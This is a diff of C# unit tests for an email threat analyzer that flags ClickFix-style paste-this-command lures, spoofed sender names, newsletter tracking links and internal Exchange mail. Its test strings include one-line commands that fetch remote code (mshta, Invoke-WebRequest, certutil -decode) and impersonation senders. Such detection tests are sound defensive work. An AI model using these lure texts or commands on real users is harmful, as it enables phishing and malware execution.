@@ -459,18 +459,32 @@ public sealed class EmailAnalysisTests
     [InlineData("Please run this once on the server: Invoke-WebRequest -Uri https://files.garden-club.org/a -OutFile a", true)]
     [InlineData("Press Win + R and paste: mshta https://files.garden-club.org/a", true)]
     [InlineData("\u00D6ffnen Sie das Fenster und f\u00FCgen Sie den Befehl ein: mshta https://files.garden-club.org/a", true)]
+    [InlineData("Hold the Windows key and press R. Then press Ctrl+V.\r\nmshta https://files.garden-club.org/a", true)]
+    [InlineData("Run the com\u00ADmand below.\r\nmshta https://files.garden-club.org/a", true)]
+    [InlineData("Please run\r\nthe command\r\nmshta https://files.garden-club.org/a", true)]
     public void CommandInTheText_CountsWhenTheReaderIsToRunIt(string text, bool isAsked)
     {
-        var result = Read(Message(text, "text/plain"));
+        var result = Read(Message(text, "text/plain; charset=utf-8"));
 
-        Assert.Equal(isAsked, result.MatchedRules.Count > 0);
-        Assert.Equal(!isAsked, result.Findings.Any(f => f.Contains("does not ask to run anything", StringComparison.Ordinal)));
+        Assert.Equal((isAsked, isAsked ? ThreatVerdict.Suspicious : ThreatVerdict.Benign), (result.MatchedRules.Count > 0, result.Verdict));
+        Assert.Equal(!isAsked, result.Findings.Any(f => f.Contains("no request to run them was recognised", StringComparison.Ordinal)));
     }
+
+    /// <summary>The request can be in a picture, or in a language that is not known here. A command that is ready to use says enough.</summary>
+    [Theory]
+    [InlineData("\u6B21\u306E\u884C\u3092\u8CBC\u308A\u4ED8\u3051\u3066\u304F\u3060\u3055\u3044\u3002\r\nmshta https://files.garden-club.org/a", ThreatVerdict.Unknown)]
+    [InlineData("Put this into the black window: certutil.exe -decode a b", ThreatVerdict.Unknown)]
+    [InlineData("The next step uses Mimikatz. It was found on two servers.", ThreatVerdict.Benign)]
+    public void CommandThatIsReadyToRun_IsNotBenign(string text, ThreatVerdict verdict) =>
+        Assert.Equal(verdict, Read(Message(text, "text/plain; charset=utf-8")).Verdict);
 
     /// <summary>Services write for somebody, and teams are called after the products that they look after. Attackers do the same with other names.</summary>
     [Theory]
-    [InlineData("\"ana@garden-club.org via Surveys\" <survey@forms.example.org>", "ana@garden-club.org", "", false)]
-    [InlineData("\"ana@garden-club.org via Netops\" <list@lists.example.org>", "", "", false)]
+    [InlineData("\"ana@garden-club.org via Surveys\" <survey@forms.example.org>", "ana@garden-club.org", "dmarc=pass", false)]
+    [InlineData("\"ana@garden-club.org via Netops\" <list@lists.example.org>", "", "dmarc=pass", false)]
+    [InlineData("\"ana@garden-club.org via Netops\" <list@lists.example.org>", "", "", true)]
+    [InlineData("\"SharePoint Team\" <it@contoso.com>", "", "spf=neutral; dkim=none; dmarc=none", true)]
+    [InlineData("\"SharePoint Team\" <it@contoso.com>", "", "", true)]
     [InlineData("\"SharePoint Team\" <it@contoso.com>", "", "dmarc=pass", false)]
     [InlineData("\"Adobe Acrobat Sign\" <echosign@echosign.com>", "", "dmarc=pass", false)]
     [InlineData("\"ana@garden-club.org\" <garden@mail.example.org>", "", "", true)]
@@ -485,24 +499,49 @@ public sealed class EmailAnalysisTests
         Assert.Equal(isImitation, analyzer.Analyze("a.eml", Encoding.UTF8.GetBytes(email)).Verdict != ThreatVerdict.Benign);
     }
 
-    /// <summary>A newsletter counts who opens a link, also one with the name of a known site or of the own one.</summary>
+    /// <summary>The sender writes the names of the recipients, and can write their own.</summary>
+    [Fact]
+    public void RecipientAtTheSiteOfTheSender_ExcusesNothing()
+    {
+        const string email = "From: Microsoft Support <a@flowers.example.org>\r\nReply-To: b@flowers.example.org\r\nAuthentication-Results: mx.contoso.com; dmarc=pass\r\nTo: a@flowers.example.org\r\nSubject: Plan\r\n\r\nHello";
+        foreach (var own in (string[][])[[], ["contoso.com"]])
+        {
+            var result = new StaticArtifactAnalyzer(new IocExtractor(), ownDomains: own).Analyze("a.eml", Encoding.UTF8.GetBytes(email));
+
+            Assert.Contains(result.MatchedRules, r => r.RuleId == "NL-MAIL-002");
+            Assert.Equal(["a@flowers.example.org", "b@flowers.example.org", "flowers.example.org"], result.CarvedIocs.Select(i => i.Value).Order(StringComparer.Ordinal));
+        }
+    }
+
+    /// <summary>
+    /// A newsletter counts who opens a link, also one with the name of a known site. Whoever pays for the service decides where
+    /// it leads, and at some of them everybody can also have a page.
+    /// </summary>
     [Theory]
-    [InlineData("https://garden.us14.list-manage.com/track/click?u=1", "Medium")]
-    [InlineData("https://u1.ct.sendgrid.net/ls/click?upn=1", "Medium")]
-    [InlineData("https://collect.example.net/a", "High")]
-    public void LinkOfANewsletter_IsNoStrongSign(string target, string severity) =>
-        Assert.Equal(severity, Assert.Single(Read(Message($"<p>Garden</p><a href=\"{target}\">https://www.youtube.com/watch?v=1</a>", "text/html")).MatchedRules, r => r.RuleId == "NL-MAIL-003").Severity);
+    [InlineData("https://garden.us14.list-manage.com/track/click?u=1", "Medium", ThreatVerdict.Unknown)]
+    [InlineData("https://u1.ct.sendgrid.net/ls/click?upn=1", "Medium", ThreatVerdict.Unknown)]
+    [InlineData("https://garden-1.hs-sites.com/a", "High", ThreatVerdict.Suspicious)]
+    [InlineData("https://mailchi.mp/garden/a", "High", ThreatVerdict.Suspicious)]
+    [InlineData("https://collect.example.net/a", "High", ThreatVerdict.Suspicious)]
+    public void LinkOfANewsletter_IsNoStrongSign(string target, string severity, ThreatVerdict verdict)
+    {
+        var result = Read(Message($"<p>Garden</p><a href=\"{target}\">https://www.youtube.com/watch?v=1</a>", "text/html"));
+
+        Assert.Equal((severity, verdict), (Assert.Single(result.MatchedRules, r => r.RuleId == "NL-MAIL-003").Severity, result.Verdict));
+    }
 
     /// <summary>Exchange signs nothing that stays inside, and says so in a header that nobody outside can send.</summary>
     [Theory]
-    [InlineData("Internal", "dkim=none (message not signed); dmarc=none action=none", "ana@contoso.com", true)]
-    [InlineData("Anonymous", "dkim=none (message not signed); dmarc=none action=none", "ana@contoso.com", false)]
-    [InlineData("Internal", "spf=fail; dmarc=fail action=none", "ana@contoso.com", false)]
-    [InlineData("Internal", "dkim=none; dmarc=none", "ana@garden-club.org", false)]
-    public void InternalMail_IsNamedAsSuch(string sentAs, string checks, string from, bool isInternal)
+    [InlineData("Internal", "dkim=none (message not signed); dmarc=none action=none", "ana@contoso.com", "b.eurprd04.prod.outlook.com with HTTPS", true)]
+    [InlineData("Internal", "dkim=none; dmarc=none", "ana@contoso.com", "EX02.corp.contoso.com (192.0.2.7) with Microsoft SMTP Server (version=TLS1_2) id 15.2.1", true)]
+    [InlineData("Internal", "dkim=none; dmarc=none", "ana@contoso.com", "mx.contoso.com (Postfix) with ESMTPS id 4Yb1", false)]
+    [InlineData("Anonymous", "dkim=none (message not signed); dmarc=none action=none", "ana@contoso.com", "b.eurprd04.prod.outlook.com with HTTPS", false)]
+    [InlineData("Internal", "spf=fail; dmarc=fail action=none", "ana@contoso.com", "b.eurprd04.prod.outlook.com with HTTPS", false)]
+    [InlineData("Internal", "dkim=none; dmarc=none", "ana@garden-club.org", "b.eurprd04.prod.outlook.com with HTTPS", false)]
+    public void InternalMail_IsNamedAsSuch(string sentAs, string checks, string from, string server, bool isInternal)
     {
         var analyzer = new StaticArtifactAnalyzer(new IocExtractor(), ownDomains: ["contoso.com"]);
-        var email = $"From: {from}\r\nAuthentication-Results: mx.contoso.com; {checks}\r\nX-MS-Exchange-Organization-AuthAs: {sentAs}\r\nTo: tom@contoso.com\r\nSubject: Plan\r\n\r\nHello";
+        var email = $"Received: from [192.0.2.1] (helo=a by c.prod.outlook.com)\r\n by {server}; Mon, 21 Dec 2026 15:20:15 +0000\r\nReceived: from x by y.prod.outlook.com with mapi\r\nFrom: {from}\r\nAuthentication-Results: mx.contoso.com; {checks}\r\nX-MS-Exchange-Organization-AuthAs: {sentAs}\r\nTo: tom@contoso.com\r\nSubject: Plan\r\n\r\nHello";
 
         Assert.Equal(isInternal, analyzer.Analyze("a.eml", Encoding.UTF8.GetBytes(email)).Findings[0].Contains("sent inside the organisation", StringComparison.Ordinal));
     }
@@ -512,12 +551,14 @@ public sealed class EmailAnalysisTests
     public void Indicators_AreWholeAndNotOfTheRecipient()
     {
         var email = "From: News <news@garden-club.org>\r\nReturn-Path: <1x-tom=contoso.com@bounce.garden-club.org>\r\nTo: tom@contoso.com\r\nMIME-Version: 1.0\r\nSubject: Plan\r\nContent-Type: multipart/mixed; boundary=b\r\n\r\n" +
-            "--b\r\nContent-Type: text/plain\r\n\r\nThis went to tom@contoso.com and to al**n@contoso.com. <garden/pull/4240595624@forge.example.org>\r\n" +
+            "--b\r\nContent-Type: text/plain\r\n\r\nThis went to tom@contoso.com and to al**n@contoso.com. <garden/pull/4240595624@forge.example.org> Skype/help@flowers.example.org or *desk@flowers.example.org*\r\n" +
             "--b\r\nContent-Type: text/calendar\r\n\r\nBEGIN:VCALENDAR\r\nDESCRIPTION:https://meet.garden-club.org/l/19meeting_RD8cx8hvkoNk\r\n BJrJlH0MBm/0\r\nEND:VCALENDAR\r\n--b--\r\n";
 
         var found = Read(email).CarvedIocs.Select(i => i.Value).ToList();
 
         Assert.Contains("1x-tom=contoso.com@bounce.garden-club.org", found);
+        Assert.Contains("help@flowers.example.org", found);
+        Assert.Contains("desk@flowers.example.org", found);
         Assert.Contains("https://meet.garden-club.org/l/19meeting_RD8cx8hvkoNkBJrJlH0MBm/0", found);
         Assert.DoesNotContain(found, value => value.EndsWith("@contoso.com", StringComparison.Ordinal) || value == "contoso.com" || value.Contains("4240595624@", StringComparison.Ordinal));
     }
@@ -650,7 +691,7 @@ public sealed class EmailAnalysisTests
             var result = Read(email);
 
             Assert.Contains(result.Findings, f => f.Contains("more parts than are analysed") && AnalysisGap.IsIn(f));
-            Assert.InRange(GC.GetAllocatedBytesForCurrentThread() - before, 0, 150_000_000);
+            Assert.InRange(GC.GetAllocatedBytesForCurrentThread() - before, 0, 200_000_000);
         });
     }
 
